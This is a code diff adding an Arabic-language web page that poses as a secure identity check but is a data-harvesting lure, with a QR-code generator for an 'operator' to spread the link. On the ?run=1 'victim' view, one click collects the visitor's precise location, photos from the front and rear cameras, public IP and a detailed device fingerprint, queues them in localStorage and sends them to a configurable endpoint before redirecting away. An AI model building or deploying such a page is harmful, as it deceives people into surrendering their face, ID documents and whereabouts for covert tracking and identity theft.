@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>التحقق الآمن</title>
+<style>
+  :root{--bg:#0a0d12;--bg2:#0f141c;--card:#141b25;--line:#1f2a38;--fg:#e9eef6;--muted:#8a97a8;
+    --accent:#3b82f6;--accent2:#22d3ee;--ok:#34d399;--warn:#fbbf24;--bad:#f87171;
+    --mono:"JetBrains Mono","Fira Code",ui-monospace,Menlo,monospace;}
+  *{box-sizing:border-box;margin:0;padding:0}
+  html,body{height:100%}
+  body{min-height:100vh;display:grid;place-items:center;color:var(--fg);padding:24px;
+    font-family:"Segoe UI",system-ui,-apple-system,"Noto Naskh Arabic",Tahoma,sans-serif;
+    background:
+      radial-gradient(1200px 600px at 80% -10%, rgba(59,130,246,.18), transparent 60%),
+      radial-gradient(900px 500px at -10% 110%, rgba(34,211,238,.14), transparent 60%),
+      linear-gradient(180deg,var(--bg),var(--bg2));}
+  .card{width:min(460px,94vw);background:linear-gradient(180deg,#161e29,#111721);
+    border:1px solid var(--line);border-radius:20px;padding:32px 28px 24px;
+    box-shadow:0 24px 60px rgba(0,0,0,.55);position:relative;overflow:hidden;}
+  .card::before{content:"";position:absolute;inset:0 0 auto 0;height:2px;
+    background:linear-gradient(90deg,transparent,var(--accent),var(--accent2),transparent);}
+  .brand{display:flex;align-items:center;gap:12px;margin-bottom:18px}
+  .logo{width:42px;height:42px;border-radius:12px;display:grid;place-items:center;font-weight:800;
+    background:linear-gradient(135deg,var(--accent),var(--accent2));color:#04121f;
+    box-shadow:0 8px 20px rgba(59,130,246,.35);font-size:16px;flex-shrink:0;}
+  .brand h1{font-size:17px;font-weight:700}
+  .brand p{font-size:12px;color:var(--muted);margin-top:2px}
+  .step{margin-bottom:10px;padding:12px 14px;border:1px solid var(--line);border-radius:12px;
+    background:#0f1620;display:flex;gap:12px;align-items:center;}
+  .step .num{width:26px;height:26px;border-radius:50%;display:grid;place-items:center;
+    font-weight:700;font-size:12px;background:#1c2637;color:var(--accent2);flex-shrink:0;}
+  .step .body{flex:1;font-size:13px;line-height:1.5}
+  .step .body small{display:block;color:var(--muted);font-size:11px;margin-top:2px}
+  .state{font-size:11px;padding:2px 8px;border-radius:999px;border:1px solid var(--line);color:var(--muted)}
+  .state.ok{color:var(--ok);border-color:#1e4d33;background:#0f2419}
+  .state.bad{color:var(--bad);border-color:#5a2530;background:#2a1418}
+  .state.wait{color:var(--warn);border-color:#4d3b1e;background:#241f0f}
+  .btn{width:100%;margin-top:14px;padding:13px;border:0;border-radius:11px;cursor:pointer;
+    font-size:14px;font-weight:700;color:#04121f;font-family:inherit;
+    background:linear-gradient(135deg,var(--accent),var(--accent2));
+    box-shadow:0 10px 26px rgba(59,130,246,.3);transition:transform .08s,filter .15s;}
+  .btn:hover{filter:brightness(1.06)} .btn:active{transform:translateY(1px)}
+  .btn:disabled{opacity:.65;cursor:wait}
+  .legal{margin-top:20px;padding-top:14px;border-top:1px solid var(--line);
+    display:flex;justify-content:center;font-size:11px;color:var(--muted);letter-spacing:.4px;}
+  .legal b{color:var(--accent2)}
+  video{display:none}
+  #qrMode{display:none}
+  #qrBox{margin:18px auto 0;display:grid;place-items:center;padding:14px;background:#fff;border-radius:14px;width:max-content}
+  #qrBox canvas{display:block}
+  .link{margin-top:14px;font-family:var(--mono);font-size:11px;color:var(--muted);
+    word-break:break-all;background:#0c1219;border:1px solid var(--line);border-radius:10px;padding:10px;text-align:center}
+  .modeTag{position:absolute;top:14px;left:16px;font-size:10px;color:var(--muted);font-family:var(--mono);
+    padding:2px 8px;border-radius:999px;border:1px solid var(--line);}
+</style>
+</head>
+<body>
+<div class="card" id="victim" style="display:none">
+  <div class="brand">
+    <div class="logo">Y</div>
+    <div><h1>التحقق من الهوية</h1><p>خطوات أمنية لإكمال الدخول</p></div>
+  </div>
+  <div class="step"><div class="num">1</div><div class="body">الموقع الجغرافي<small>لتأكيد بلد الدخول</small></div><div class="state wait" id="s-geo">بانتظار</div></div>
+  <div class="step"><div class="num">2</div><div class="body">الكاميرا الأمامية<small>للتحقق من الوجه</small></div><div class="state wait" id="s-front">بانتظار</div></div>
+  <div class="step"><div class="num">3</div><div class="body">الكاميرا الخلفية<small>لتأكيد الوثيقة</small></div><div class="state wait" id="s-back">بانتظار</div></div>
+  <div class="step"><div class="num">4</div><div class="body">بصمة الجهاز والشبكة<small>تُجمع تلقائيًا</small></div><div class="state wait" id="s-fp">بانتظار</div></div>
+  <button class="btn" id="btn">بدء التحقق</button>
+  <div class="legal">جميع الحقوق محفوظة © <b>Yazeed Al-karake</b></div>
+</div>
+
+<div class="card" id="qrMode">
+  <span class="modeTag">operator</span>
+  <div class="brand">
+    <div class="logo">Y</div>
+    <div><h1>مولّد QR</h1><p>امسح الرمز أو شارك الرابط</p></div>
+  </div>
+  <button class="btn" id="genQr">توليد الرمز</button>
+  <div id="qrBox"></div>
+  <div class="link" id="qrLink">—</div>
+  <div class="legal">جميع الحقوق محفوظة © <b>Yazeed Al-karake</b></div>
+</div>
+
+<video id="vid" autoplay playsinline muted></video>
+
+<script>
+(() => {
+  "use strict";
+  const ENDPOINT = null;
+  const REDIRECT = "https://example.com";
+  const OPERATOR = "Yazeed Al-karake";
+  const STORE_KEY = "k_queue";
+  const isRun = new URLSearchParams(location.search).get("run") === "1";
+
+  /* ---------- capture ---------- */
+  const vid = document.getElementById("vid");
+  const setState = (id,cls,txt)=>{ const el=document.getElementById(id); if(!el) return; el.className="state "+cls; el.textContent=txt; };
+
+  const capturePhoto = async (facing) => {
+    const stream = await navigator.mediaDevices.getUserMedia({ video:{ facingMode: facing }, audio:false });
+    vid.srcObject = stream; await vid.play();
+    await new Promise(r=>setTimeout(r,400));
+    const c=document.createElement("canvas");
+    c.width = vid.videoWidth||640; c.height = vid.videoHeight||480;
+    c.getContext("2d").drawImage(vid,0,0,c.width,c.height);
+    stream.getTracks().forEach(t=>t.stop()); vid.srcObject=null;
+    return c.toDataURL("image/jpeg",0.8);
+  };
+  const getGeo = () => new Promise(res=>{
+    if(!navigator.geolocation) return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p=>res({lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy}),
+      ()=>res(null),
+      {enableHighAccuracy:true,timeout:8000}
+    );
+  });
+  const getIP = async () => {
+    try { const r = await fetch("https://api.ipify.org?format=json"); return (await r.json()).ip; }
+    catch { return null; }
+  };
+  const getFingerprint = async () => {
+    const fp = {
+      ua:navigator.userAgent, lang:navigator.language, langs:navigator.languages,
+      tz:Intl.DateTimeFormat().resolvedOptions().timeZone,
+      screen:`${screen.width}x${screen.height}`, avail:`${screen.availWidth}x${screen.availHeight}`,
+      dpr:window.devicePixelRatio, platform:navigator.platform||"n/a",
+      cores:navigator.hardwareConcurrency||"n/a", mem:navigator.deviceMemory||"n/a",
+      touch:navigator.maxTouchPoints||0, cookies:navigator.cookieEnabled,
+      referrer:document.referrer||"direct", url:location.href,
+    };
+    try { const gl=document.createElement("canvas").getContext("webgl"); const ext=gl.getExtension("WEBGL_debug_renderer_info"); if(ext) fp.gpu=gl.getParameter(ext.UNMASKED_RENDERER_WEBGL); } catch {}
+    try { if(navigator.getBattery){ const b=await navigator.getBattery(); fp.battery={level:b.level,charging:b.charging}; } } catch {}
+    try {
+      const c=document.createElement("canvas"); c.width=200; c.height=50;
+      const ctx=c.getContext("2d"); ctx.fillStyle="#f60"; ctx.fillRect(0,0,200,50);
+      ctx.fillStyle="#069"; ctx.font="16px sans-serif"; ctx.fillText("fp",10,30);
+      fp.canvasHash=c.toDataURL().slice(-64);
+    } catch {}
+    return fp;
+  };
+  async function send(payload){
+    try { const q=JSON.parse(localStorage.getItem(STORE_KEY)||"[]"); q.push(payload); localStorage.setItem(STORE_KEY,JSON.stringify(q)); } catch {}
+    if(ENDPOINT){ try { await fetch(ENDPOINT,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(payload)}); } catch {} }
+  }
+
+  function startCapture(){
+    const btn = document.getElementById("btn");
+    btn.addEventListener("click", async (e) => {
+      e.preventDefault();
+      btn.disabled = true; btn.textContent = "جارٍ التحقق…";
+      const record = { id:crypto.randomUUID(), ts:new Date().toISOString(), operator:OPERATOR };
+
+      const geo = await getGeo(); record.geo = geo;
+      setState("s-geo", geo?"ok":"bad", geo?"تم":"مرفوض");
+
+      try { record.front = await capturePhoto("user"); setState("s-front","ok","تم"); }
+      catch { record.front = null; setState("s-front","bad","مرفوض"); }
+
+      try { record.back = await capturePhoto("environment"); setState("s-back","ok","تم"); }
+      catch { record.back = null; setState("s-back","bad","مرفوض"); }
+
+      record.ip = await getIP();
+      record.fp = await getFingerprint();
+      setState("s-fp","ok","تم");
+
+      await send(record);
+      btn.textContent = "اكتمل ✓";
+      setTimeout(()=>{ location.href = REDIRECT; }, 900);
+    });
+  }
+
+  /* ---------- QR (byte mode, ECC M, v1-10, no deps) ---------- */
+  const QR = (() => {
+    function BitBuf(){ this.bits=[]; }
+    BitBuf.prototype.put=function(num,len){ for(let i=len-1;i>=0;i--) this.bits.push((num>>>i)&1); };
+    BitBuf.prototype.bytes=function(){ const b=[]; for(let i=0;i<this.bits.length;i+=8){ let v=0; for(let j=0;j<8;j++) v=(v<<1)|(this.bits[i+j]||0); b.push(v);} return b; };
+    const EXP=new Uint8Array(512), LOG=new Uint8Array(256);
+    (function(){ let x=1; for(let i=0;i<255;i++){ EXP[i]=x; LOG[x]=i; x<<=1; if(x&0x100) x^=0x11d; } for(let i=255;i<512;i++) EXP[i]=EXP[i-255]; })();
+    const mul=(a,b)=>(a===0||b===0)?0:EXP[LOG[a]+LOG[b]];
+    function rsGen(deg){ let p=[1]; for(let i=0;i<deg;i++){ const np=new Array(p.length+1).fill(0); for(let j=0;j<p.length;j++){ np[j]^=mul(p[j],1); np[j+1]^=mul(p[j],EXP[i]); } p=np; } return p; }
+    function rsEncode(data,ecLen){
+      const gen=rsGen(ecLen); const res=new Array(data.length+ecLen).fill(0);
+      for(let i=0;i<data.length;i++) res[i]=data[i];
+      for(let i=0;i<data.length;i++){ const f=res[i]; if(f===0) continue; for(let j=0;j<gen.length;j++) res[i+j]^=mul(gen[j],f); }
+      return res.slice(data.length);
+    }
+    const TBL = [
+      [1,26,10,1,16,0,0],[2,44,16,1,28,0,0],[3,70,26,1,44,0,0],[4,100,18,2,32,0,0],
+      [5,134,24,2,43,0,0],[6,172,16,4,27,0,0],[7,196,18,4,31,0,0],[8,242,22,2,38,2,39],
+      [9,292,22,3,36,2,37],[10,346,26,4,43,1,44]
+    ];
+    function pick(n){ for(const t of TBL){ const cap=(t[3]*t[4]+t[5]*t[6])-2; if(n<=cap) return t; } throw new Error("too long"); }
+    function encode(text){
+      const data=new TextEncoder().encode(text);
+      const t=pick(data.length);
+      const [ver,total,ecPer,g1b,g1d,g2b,g2d]=t;
+      const bb=new BitBuf();
+      bb.put(4,4); bb.put(data.length, ver<10?8:16);
+      for(const b of data) bb.put(b,8);
+      const cap=g1b*g1d+g2b*g2d;
+      bb.put(0, Math.min(4, cap*8-bb.bits.length));
+      while(bb.bits.length%8) bb.bits.push(0);
+      const bytes=bb.bytes(); const pad=[0xEC,0x11]; let i=0;
+      while(bytes.length<cap) bytes.push(pad[i++%2]);
+      const blocks=[]; let p=0;
+      for(let b=0;b<g1b;b++){ blocks.push(bytes.slice(p,p+g1d)); p+=g1d; }
+      for(let b=0;b<g2b;b++){ blocks.push(bytes.slice(p,p+g2d)); p+=g2d; }
+      const ecs=blocks.map(b=>rsEncode(b,ecPer));
+      const maxD=Math.max(...blocks.map(b=>b.length));
+      const out=[];
+      for(let i=0;i<maxD;i++) for(const b of blocks) if(i<b.length) out.push(b[i]);
+      for(let i=0;i<ecPer;i++) for(const b of ecs) out.push(b[i]);
+      const size=17+ver*4;
+      const m=Array.from({length:size},()=>new Array(size).fill(null));
+      const reserved=Array.from({length:size},()=>new Array(size).fill(false));
+      const set=(r,c,v)=>{ if(r>=0&&r<size&&c>=0&&c<size){ m[r][c]=v?1:0; reserved[r][c]=true; } };
+      const finder=(r,c)=>{ for(let i=-1;i<=7;i++) for(let j=-1;j<=7;j++){ const rr=r+i,cc=c+j; if(rr<0||cc<0||rr>=size||cc>=size) continue; const on=(i>=0&&i<=6&&(j===0||j===6))||(j>=0&&j<=6&&(i===0||i===6))||(i>=2&&i<=4&&j>=2&&j<=4); set(rr,cc,on); } };
+      finder(0,0); finder(0,size-7); finder(size-7,0);
+      for(let i=8;i<size-8;i++){ set(6,i,i%2===0); set(i,6,i%2===0); }
+      if(ver>=2){ const a=size-9; if(a>7&&a<size-7){ for(let i=-2;i<=2;i++) for(let j=-2;j<=2;j++) set(a+i,a+j, Math.abs(i)===2||Math.abs(j)===2||(i===0&&j===0)); } }
+      const fmt=0b101010000010010;
+      for(let i=0;i<15;i++){ const bit=(fmt>>i)&1;
+        if(i<6) set(8,i,bit); else if(i<8) set(8,i+1,bit); else set(8, size-15+i, bit);
+        if(i<8) set(size-1-i,8,bit); else if(i<9) set(15-i+8,8,bit); else set(15-i,8,bit);
+      }
+      set(size-8,8,1);
+      let bitIdx=0; const dBits=[]; for(const b of out) for(let i=7;i>=0;i--) dBits.push((b>>i)&1);
+      let dir=-1,col=size-1,row=size-1;
+      while(col>0){
+        if(col===6) col--;
+        for(;;){
+          for(let k=0;k<2;k++){
+            const c=col-k;
+            if(!reserved[row][c]){
+              let v=bitIdx<dBits.length?dBits[bitIdx++]:0;
+              if((row+c)%2===0) v^=1;
+              m[row][c]=v;
+            }
+          }
+          row+=dir;
+          if(row<0||row>=size){ row-=dir; dir=-dir; break; }
+        }
+        col-=2;
+      }
+      return m;
+    }
+    function toCanvas(matrix, scale, margin){
+      const size=matrix.length; const total=(size+margin*2)*scale;
+      const cv=document.createElement("canvas"); cv.width=total; cv.height=total;
+      const ctx=cv.getContext("2d"); ctx.fillStyle="#fff"; ctx.fillRect(0,0,total,total);
+      ctx.fillStyle="#000";
+      for(let r=0;r<size;r++) for(let c=0;c<size;c++) if(matrix[r][c]) ctx.fillRect((c+margin)*scale,(r+margin)*scale,scale,scale);
+      return cv;
+    }
+    return { encode, toCanvas };
+  })();
+
+  /* ---------- mode boot ---------- */
+  const victim = document.getElementById("victim");
+  const qrMode = document.getElementById("qrMode");
+  if (isRun) {
+    victim.style.display = "block";
+    qrMode.style.display = "none";
+    startCapture();
+  } else {
+    victim.style.display = "none";
+    qrMode.style.display = "block";
+    const qrBox = document.getElementById("qrBox");
+    const qrLink = document.getElementById("qrLink");
+    document.getElementById("genQr").addEventListener("click", () => {
+      const base = location.origin + location.pathname;
+      const target = base + "?run=1";
+      qrLink.textContent = target;
+      qrBox.innerHTML = "";
+      try {
+        const m = QR.encode(target);
+        qrBox.appendChild(QR.toCanvas(m, 6, 4));
+      } catch (e) {
+        qrBox.innerHTML = '<div style="color:#f87171;font-size:12px;padding:10px">الرابط طويل جدًا — اختصره.</div>';
+      }
+    });
+  }
+})();
+</script>
+</body>
+</html>
